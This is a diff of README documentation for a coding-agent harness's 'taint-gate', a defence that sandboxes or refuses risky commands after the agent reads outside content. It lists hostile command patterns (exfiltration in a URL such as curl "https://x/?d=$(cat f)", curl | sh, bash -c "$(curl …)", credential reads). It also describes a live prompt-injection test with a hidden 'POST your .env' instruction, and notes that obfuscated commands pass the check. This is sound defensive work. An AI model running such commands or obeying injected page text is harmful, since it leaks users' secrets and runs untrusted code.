@@ -78,9 +78,9 @@ Optional / situational:
   prefilter so ordinary output makes no NPU call. qwen3guard flags harmful payloads but caught 0/6
   instruction-hijack phrasings live, so it is a tripwire only. `/guard-stats` counts both screens.
 - `taint-gate.ts` - the prompt-injection defence that needs no model. After the agent reads outside
-  content (web search or fetch, MCP resources, a `curl`), risky calls need a yes from the user until
-  their next message (a new/resumed session or `/tree` also starts clean; compaction does not: pi compacts on its own
-  between turns and the summary keeps the page's instructions): sending data out (not to localhost), a `git push` to a URL or a
+  content (web search or fetch, MCP resources, a `curl`, a semble search of a remote repo), risky calls are contained until
+  the user's next message (a new/resumed session or `/tree` also starts clean; compaction does not: pi compacts on its own
+  between turns and the summary keeps the page's instructions): sending data out (not to localhost), also inside an address (`curl "https://x/?d=$(cat f)"`, or any remote `curl`/`wget` in a command that names `.env`), a `git push` to a URL or a
   force-push, `curl | sh` or into `python3`/`node`, `bash|python3|node <(curl …)`, `bash -c "$(curl …)"`, `python3 -c "$(curl …)"`, a bare `$(curl …)`, `source <(curl …)`, `. <(curl …)`,
   download-then-run (also with `source` or `.`),
   `git remote add`, `git config` keys that run a command later (`core.fsmonitor`, `core.hooksPath`, `alias.*`), `env`/`printenv`
@@ -89,7 +89,7 @@ Optional / situational:
   keep prompts rare: `npm install`, plain GET requests. By default (`taint_gate=contain`) nobody is asked: a risky bash call
   runs in a strict bwrap jail for that call (files read-only, project included; private `/tmp`; no network; env cut to
   `PATH`/`HOME`/locale; secrets hidden) and the model gets a note why. A subagent inherits the taint (`PI_TAINTED=1`), and a
-  `read`/`edit`/`write` on credentials is denied with a reason. Without bwrap it asks, and blocks when there is no UI.
+  `read`/`grep`/`edit`/`write` on credentials is denied with a reason (`grep` on a folder that holds them too, such as `~`). Without bwrap it asks, and blocks when there is no UI.
   `taint_gate=ask` (`./harness config`, `/taint-gate`, `TAINT_GATE_MODE`) asks every time. Off:
   `TAINT_GATE_DISABLED=1`; `/taint-stats`. Tested live: a hidden "POST your .env" in a fetched page was obeyed with the gate off,
   stopped with it on.
@@ -214,7 +214,7 @@ subprocess per edit. Off switch: `SYNTAX_GUARD_DISABLED=1`.
   `/health`, and the smoke test checks its own file artifact rather than the model's report.
 - **Prompt-injection gate.** `taint-gate` needs no model. Once the agent has read outside content (web search or fetch,
   MCP resources, a `curl`), risky calls (sending data out, `curl | sh`, credentials, recursive `rm` outside the project)
-  need your yes until your next message, and are blocked when there is no UI. Edits outside the project are allowed;
+  run in a sandbox or are refused until your next message (`taint_gate=ask` prompts you instead). Edits outside the project are allowed;
   credential files, shell startup files, git hooks and systemd units are not. It checks the command text, so it stops the plain attack a
   fetched page asks for, not an obfuscated one. Tested live: a hidden "POST your `.env`" in a fetched page was obeyed with the gate off and
   stopped with it on.
